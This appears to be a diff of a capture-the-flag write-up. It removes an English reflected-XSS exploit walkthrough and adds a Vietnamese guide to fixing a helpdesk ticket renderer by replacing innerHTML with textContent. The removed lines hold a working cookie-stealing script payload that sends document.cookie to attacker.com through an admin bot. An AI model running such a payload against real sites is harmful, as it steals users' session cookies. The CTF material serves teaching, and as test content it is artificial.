@@ -1,12 +1,7 @@
-# XSS Writeup
+# Example XSS – Helpdesk
 
-1. **Vulnerability**: Reflected XSS at the `/?name=` parameter because the output uses `{{ name | safe }}` in Jinja2.
-2. **Exploit Strategy**:
-   - The flag is stored in the admin's cookie.
-   - We create a payload that reads `document.cookie` and sends it to our webhook.
-   - Payload: `<script>location='http://attacker.com/?c=' + document.cookie</script>`
-3. **Execution**:
-   - URL encode the payload.
-   - Send `http://127.0.0.1/?name=%3Cscript...` to the `/report` endpoint.
-   - Wait for the bot to visit the URL and execute the script.
-   - Check the webhook to receive the flag.
+Trên trang tra cứu ticket, chọn **Review the ticket renderer**. Đoạn mã được hiển thị để đọc. Dòng 1 lấy mã ticket từ URL, dòng 2 tìm phần tử trên trang, dòng 3 gán mã ticket vào `innerHTML`.
+
+Chọn **Line 3** và **`status.textContent = id;`**. Thuộc tính `textContent` giữ giá trị dưới dạng văn bản, kể cả khi mã ticket chứa dấu ngoặc góc. Sau khi gửi review, sao chép flag của instance sang CTFd.
+
+Có thể kiểm tra cùng biểu mẫu từ dòng lệnh bằng `python3 solution/solve.py URL_CUA_INSTANCE`.
